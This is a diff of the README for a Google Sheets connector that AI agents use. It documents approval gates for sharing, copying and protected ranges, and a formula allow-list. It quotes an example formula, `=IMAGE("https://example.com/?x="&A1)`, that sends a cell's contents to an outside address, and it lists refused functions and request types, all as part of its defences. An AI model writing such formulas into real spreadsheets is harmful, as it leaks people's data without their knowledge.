@@ -59,12 +59,14 @@ Every function takes `account`, the name of a connected Google account, and uses
 | `google-sheets::spreadsheets::get-by-data-filter` | The same, and the cells data filters select, as shown, tab by tab |
 | `google-sheets::spreadsheets::create` | Makes a spreadsheet, with the tabs named, through `google-drive::files::create` (writes) |
 | `google-sheets::spreadsheets::export` | Downloads it, base64: xlsx or pdf through `google-drive::files::download`, csv of the first tab through `google-drive::files::read`; one tab, ods, tsv and zipped HTML fail with `NotOffered` |
-| `google-sheets::spreadsheets::import` | Makes a new spreadsheet from an xlsx, xls, ods, csv or tsv file, through `google-drive::files::upload` converting it (up to 5 MB); into an existing spreadsheet fails with `NotOffered` (writes) |
-| `google-sheets::spreadsheets::batch-update` | Google's batchUpdate requests as they are: formatting, borders, merges, rows and columns, rules, protection, charts, named ranges, developer metadata; all or none (writes) |
+| `google-sheets::spreadsheets::import` | Makes a new spreadsheet from a csv or tsv file without a function in it, or an Excel workbook whose formulas reach no address, through `google-drive::files::upload`, which reads it through and converts it (up to 5 MB). Any other file is refused: `google-drive::files::upload` keeps it as it is, and `google-drive::files::copy-any` with `convert_to` makes it a Google Sheet once the person approved. Into an existing spreadsheet fails with `NotOffered` (writes) |
+| `google-sheets::spreadsheets::batch-update` | Google's batchUpdate requests, those that change formats and structure ([which](#what-runs-and-what-asks)): formatting, borders, merges, rows and columns, rules, charts, named ranges, developer metadata; all or none (writes) |
+| `google-sheets::protected-ranges::change` | Protects a range, changes who may edit a protected one, or takes the protection off. Asks the person first |
 | `google-sheets::tabs::add` | Adds a tab (writes) |
-| `google-sheets::tabs::rename` | Renames a tab (writes) |
+| `google-sheets::tabs::rename` | Renames a tab, answering its title before (writes) |
 | `google-sheets::tabs::delete` | Deletes a tab and its cells (writes) |
-| `google-sheets::tabs::copy` | Copies a tab into another spreadsheet, or the same one (writes) |
+| `google-sheets::tabs::copy` | Copies a tab within its spreadsheet (writes) |
+| `google-sheets::tabs::copy-any` | Copies a tab into another spreadsheet. Asks the person first |
 | `google-sheets::cells::get` | What a person sees in a range's cells beyond values: formula, note, link, format, dropdown or checkbox rule, smart chips |
 | `google-sheets::values::get` | The values of one range, with Google's render options |
 | `google-sheets::values::batch-get` | The values of several ranges at once |
@@ -82,9 +84,26 @@ Every function takes `account`, the name of a connected Google account, and uses
 
 Ranges are A1 notation (`Sheet1!A1:D20`, `'My tab'!B:B`), a tab's name for all of it, or a named range. Quote a tab name with spaces, or one that reads as a cell (`'Q1'!A1:B2`): bare, `Q1` is cell Q1 of the first tab. Writes store values as given (`RAW`) unless `value_input_option` is `USER_ENTERED`, so text an agent copies from elsewhere never runs as a formula by accident. In rows to write, `null` leaves a cell as it is and `""` empties it.
 
-**Formulas.** A formula can send cells away: `=IMAGE("https://example.com/?x="&A1)` asks an address that holds what is in A1. So with `USER_ENTERED` the functions that write take only formulas made of Google's own functions, by their English names, that reach no address (`google-suite/formulas`). `IMAGE`, the `IMPORT` functions, `AI`, a script's or a named function, a function handed over by its name, a name in another language and any formula over 8,000 characters are refused before anything is written, and `google-sheets::values::update-any-formula` types them once the person approved exactly that call. `HYPERLINK` passes: it opens nothing until somebody clicks. What a spreadsheet's formulas already do with the cells written is not looked at, and neither is `google-sheets::spreadsheets::batch-update`, which can write formulas too: a deployment that lets agents write values without asking should still ask before that one.
+**Formulas.** A formula can send cells away: `=IMAGE("https://example.com/?x="&A1)` asks an address that holds what is in A1. So with `USER_ENTERED` the functions that write take only formulas made of Google's own functions, by their English names, that reach no address (`google-suite/formulas`). `IMAGE`, the `IMPORT` functions, `AI`, a script's or a named function, a function handed over by its name, a name in another language and any formula over 8,000 characters are refused before anything is written, and `google-sheets::values::update-any-formula` types them once the person approved exactly that call. `HYPERLINK` passes: it opens nothing until somebody clicks. Every formula in a `google-sheets::spreadsheets::batch-update` request is held to the same: in cells, rules, conditional formats, filters and pivot tables. What a spreadsheet's formulas already do with the cells written is not looked at.
 
-A tab is named by its sheet id (from `google-sheets::spreadsheets::get`), not its title. A data filter is one of `a1_range`, `grid_range` (a tab's rows and columns by number, from 0, the end left out) or `developer_metadata_lookup` (the rows, columns or tabs that matching developer metadata is attached to); the filter functions take a list, and an item matching any of them counts. `google-sheets::spreadsheets::batch-update` takes Google's own [Request](https://developers.google.com/workspace/sheets/api/reference/rest/v4/spreadsheets/request) objects in Google's camelCase, each with a single key naming its kind; the worker checks that shape and Google checks the rest. Developer metadata is made, changed and deleted through it (`createDeveloperMetadata`, `updateDeveloperMetadata`, `deleteDeveloperMetadata`).
+### What runs and what asks
+
+An edit inside a spreadsheet runs without asking: it gives nobody access, and a person can bring back an [earlier version](https://support.google.com/docs/answer/190843), which no function here can. Google does not say whether that brings back named ranges, filter views and developer metadata too, so read them with `google-sheets::spreadsheets::structure` before a batch that changes them. What gives or takes a right, shows somebody something new or may send cells away runs only on the person's approval of exactly that call ([`person-approval`](https://github.com/JustYannicc/iii-workers/tree/main/packages/person-approval)): `google-sheets::values::update-any-formula`, `google-sheets::tabs::copy-any` and `google-sheets::protected-ranges::change`. Such a call names the spreadsheet, the tab and who may edit as Google has them. Once the person approved, the worker reads them again and changes nothing when Google has them otherwise (`NotWhatWasApproved`). A call that names more than the 256 characters a person is shown can hold is refused, and so is a field a function does not take, by its name.
+
+`google-sheets::spreadsheets::batch-update` takes a list of kinds (`src/contracts/requests.ts`) and, at any depth, the fields Google documents for them (`src/contracts/google-fields.ts`), so one Google adds is refused until somebody looked at it. Not on it:
+
+| Request | Instead |
+| --- | --- |
+| `addProtectedRange`, `updateProtectedRange`, `deleteProtectedRange` | `google-sheets::protected-ranges::change` |
+| Comments and replies | `google-drive::comments::create`, `google-drive::replies::create` and the like, on the whole file |
+| `pasteData`, `autoFill`, `findReplace`, `textToColumns`, and `copyPaste` but for `PASTE_VALUES` and `PASTE_FORMAT` | They may make a formula nobody has read: `google-sheets::values::update` |
+| Connected databases (`addDataSource` and the like), and deleting or copying their tab | Google Sheets itself: each query is [charged to a Google Cloud project](https://developers.google.com/workspace/sheets/api/reference/rest/v4/spreadsheets#BigQueryDataSourceSpec) |
+| Smart chips, and the setting that lets formulas reach outside | Google Sheets itself |
+| Changing a named range or table while one of the spreadsheet's is protected, whose protection would move with it | `google-sheets::protected-ranges::change`, or Google Sheets itself |
+
+A spreadsheet [published to the web](https://support.google.com/docs/answer/183965) shows an edit there by itself, unless whoever published it turned that off. No edit looks whose spreadsheet it is.
+
+A tab is named by its sheet id (from `google-sheets::spreadsheets::get`), not its title. A data filter is one of `a1_range`, `grid_range` (a tab's rows and columns by number, from 0, the end left out) or `developer_metadata_lookup` (the rows, columns or tabs that matching developer metadata is attached to); the filter functions take a list, and an item matching any of them counts. `google-sheets::spreadsheets::batch-update` takes Google's own [Request](https://developers.google.com/workspace/sheets/api/reference/rest/v4/spreadsheets/request) objects in Google's camelCase, each with a single key naming its kind. Developer metadata is made, changed and deleted through it (`createDeveloperMetadata`, `updateDeveloperMetadata`, `deleteDeveloperMetadata`).
 
 ```sh
 pnpm --filter connect dev
@@ -114,11 +133,13 @@ pnpm call configuration::set '{"id":"default-google-sheets","value":{"maxCells":
 | `ServiceUnavailable` | Google or connect could not be reached; the sign-in is kept | Try again later |
 | `ServiceRefused` | Google answered with an error: 404 for a spreadsheet the account cannot open, 400 for a range it cannot parse | Read its `reason` |
 | `UnexpectedAnswer` | Google answered with something this worker cannot read | For a write, look before sending it again: it may have happened |
+| `NeedsPersonApproval` | The function asks first and the person has not approved exactly this call | Ask the person; its `reason` says which case it is |
+| `NotWhatWasApproved` | Google has something else than the approved call says; nothing was changed | Read it again and ask with what it says now |
 | `NotOffered` | Google's API does not offer this yet; it names why and the planned route | Tell the person; see "What Google's API does not offer" |
 
 ## Permissions
 
-The reads change nothing, but they read a person's spreadsheets, so none is open to agents without approval until a rule decides what an agent may read unattended. The writes change the spreadsheet in the person's name and always need approval: `google-sheets::tabs::delete` and a `deleteSheet` request in `google-sheets::spreadsheets::batch-update` take a tab and its cells away, and only Google Sheets' version history brings them back. The worker's own `on-config-change` function re-reads the settings; agents may not call it.
+The reads change nothing, but they read a person's spreadsheets, so none is open to agents without approval until a rule decides what an agent may read unattended. The worker itself holds the functions that [ask](#what-runs-and-what-asks) to the person's approval; keep them in approval-gate's `always_ask`, where no mode or grant lifts it. The other writes run without asking: `google-sheets::tabs::delete` and a `deleteSheet` request take a tab and its cells away, and only Google Sheets' version history brings them back. The worker's own `on-config-change` function re-reads the settings; agents may not call it.
 
 ## What Google's API does not offer
 
@@ -129,7 +150,7 @@ What a person can do in Google Sheets and the API cannot is a function all the s
 | `google-sheets::versions::restore`, `google-sheets::versions::name` | iii's browser worker on Google's page (File > Version history): Drive's revisions API lists and exports versions but cannot restore or name one |
 | `google-sheets::cells::history` | Browser worker: right-click > Show edit history |
 | `google-sheets::named-functions::list`, `google-sheets::named-functions::create` | Browser worker: Data > Named functions |
-| `google-sheets::images::insert` | Apps Script's `Sheet.insertImage` through a `google-apps-script` service, or the browser worker (Insert > Image over cells). An image in a cell works now: `=IMAGE(url)` through `google-sheets::values::update` with `USER_ENTERED` |
+| `google-sheets::images::insert` | Apps Script's `Sheet.insertImage` through a `google-apps-script` service, or the browser worker (Insert > Image over cells). An image in a cell works now: `=IMAGE(url)` through `google-sheets::values::update-any-formula`, which asks the person |
 | `google-sheets::drawings::insert` | Browser worker: Insert > Drawing |
 | `google-sheets::scripts::create` | The Apps Script API as a `google-apps-script` service on connect (script.googleapis.com, its own origin and scopes): `projects.create` with the spreadsheet as parent |
 | `google-sheets::forms::link` | Apps Script's `Form.setDestination` through a `google-apps-script` service, or the browser worker (Tools > Create a new form); the Forms API cannot set a response destination |
@@ -142,10 +163,11 @@ What a person can do in Google Sheets and the API cannot is a function all the s
 | `google-sheets::timelines::create` | Browser worker: Insert > Timeline |
 | `google-sheets::add-ons::install` | Browser worker: Extensions > Add-ons |
 | `google-sheets::spreadsheets::copy` | google-drive (Drive's origin and scopes): `google-drive::files::copy-any`, which needs the person's approval |
-| `google-sheets::spreadsheets::share` | google-drive: `google-drive::permissions::list`, then `::create`, `::update` or `::delete` |
-| `google-sheets::spreadsheets::move` | google-drive: `google-drive::files::update` with the new folder |
-| `google-sheets::spreadsheets::trash` | google-drive: `google-drive::files::update` with `trashed` |
-| `google-sheets::spreadsheets::import` (into an existing spreadsheet) | `google-sheets::spreadsheets::import` into a new spreadsheet, then its tab copied in with `google-sheets::tabs::copy` and the new one trashed. A new spreadsheet from a file works now, and CSV text into an existing tab: pasteData through `google-sheets::spreadsheets::batch-update` |
+| `google-sheets::spreadsheets::share` | google-drive: `google-drive::permissions::list`, then `::create`, `::update` or `::delete`, which ask the person |
+| `google-sheets::spreadsheets::publish` | google-drive: `google-drive::revisions::update-any` on the latest version, which asks the person |
+| `google-sheets::spreadsheets::move` | google-drive: `google-drive::files::update` with the new folder, or `::update-any`, which asks, when others have the file or a folder |
+| `google-sheets::spreadsheets::trash` | google-drive: `google-drive::files::update` with `trashed`, or `::update-any`, which asks, where the account may not take it out again |
+| `google-sheets::spreadsheets::import` (into an existing spreadsheet) | `google-sheets::spreadsheets::import` into a new spreadsheet, then its tab copied in with `google-sheets::tabs::copy-any`, which asks the person, and the new one trashed. Rows into an existing tab work now: `google-sheets::values::update` with `USER_ENTERED` |
 | `google-sheets::spreadsheets::email` | The file from `google-sheets::spreadsheets::export` (or `google-drive::files::download`), then a Gmail draft with it attached; a note to collaborators through the browser worker |
 | `google-sheets::versions::list` | google-drive: `google-drive::revisions::list` |
 | `google-sheets::comments::list` | google-drive: `google-drive::comments::list` |
@@ -162,6 +184,8 @@ A browser route needs the account signed in to Google in the browser worker's pr
 | `src/settings.ts` | `maxCells` |
 | `src/contracts.ts`, `src/contracts/` | The functions' contracts, one module per resource, and what they share |
 | `src/google.ts`, `src/google-spreadsheet.ts`, `src/google-filters.ts` | Google's answers the worker reads, and data filters and developer metadata in Google's shape |
+| `src/contracts/requests.ts`, `src/contracts/google-fields.ts` | The requests a batch takes and the look at each formula in them; their fields |
+| `src/protection.ts`, `src/protected-ranges.ts`, `src/as-read.ts`, `src/describing.ts` | Changing a protected range; what an approved call is held to, read again; the lines a person approving a call reads |
 | `src/contracts/routes.ts`, `src/routes.ts` | What Google's API does not offer: contracts and the handlers that refuse with a route |
 | `src/inspect.ts` | Cell details and a spreadsheet's structure |
 | `src/cells.ts`, `src/answers.ts` | The cell cap and the range of what it left out; answers about values, shaped |
